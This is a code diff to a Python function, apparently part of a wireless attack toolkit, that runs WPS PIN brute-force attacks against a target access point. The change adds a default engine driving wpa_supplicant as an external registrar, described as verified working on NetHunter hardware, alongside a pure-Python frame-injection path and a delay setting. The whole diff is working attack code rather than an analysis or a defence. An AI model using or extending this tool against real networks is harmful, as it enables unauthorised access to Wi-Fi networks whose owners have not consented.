@@ -41,15 +41,30 @@ def run_wps_attack(
     pins: list[str] | None = None,
     duration: float = 60.0,
     on_progress: Callable[[str], None] | None = None,
+    engine: str = "supplicant",
+    delay: float = 1.0,
 ) -> WPSAttackResult:
-    """Build a live transport + registrar attack and run it.
+    """Run a WPS PIN attack against *bssid* on *iface*.
 
-    The live transport is experimental and hardware-verified only; a run on
-    real hardware is unverified until confirmed on a NetHunter device.
+    - ``engine="supplicant"`` (default) drives the OS ``wpa_supplicant`` as an
+      external registrar (``WPS_REG``). It performs association, EAP and the
+      WSC crypto itself — verified working on NetHunter (ath9k_htc).
+    - ``engine="inhouse"`` uses the pure-Python monitor-mode transport and
+      registrar state machine. The crypto core is tested, but on-air frame
+      injection is driver-dependent and unverified on many adapters.
     """
+    if engine == "supplicant":
+        from .supplicant import Supplicant, SupplicantAttack
+
+        with Supplicant(iface=iface) as sup:
+            sup_attack = SupplicantAttack(bssid=bssid, supplicant=sup)
+            return sup_attack.run(
+                pins=pins, duration=duration, on_progress=on_progress, delay=delay
+            )
+
     if isinstance(src_mac, str):
         src_mac = bytes.fromhex(src_mac.replace(":", ""))
     bssid_bytes = bytes.fromhex(bssid.replace(":", "").lower())
     transport = LiveTransport(iface=iface, bssid=bssid_bytes, src_mac=src_mac)
     attack = RegistrarAttack(bssid=bssid, src_mac=src_mac, transport=transport)
-    return attack.run(pins=pins, duration=duration, on_progress=on_progress)
+    return attack.run(pins=pins, duration=duration, on_progress=on_progress, delay=delay)
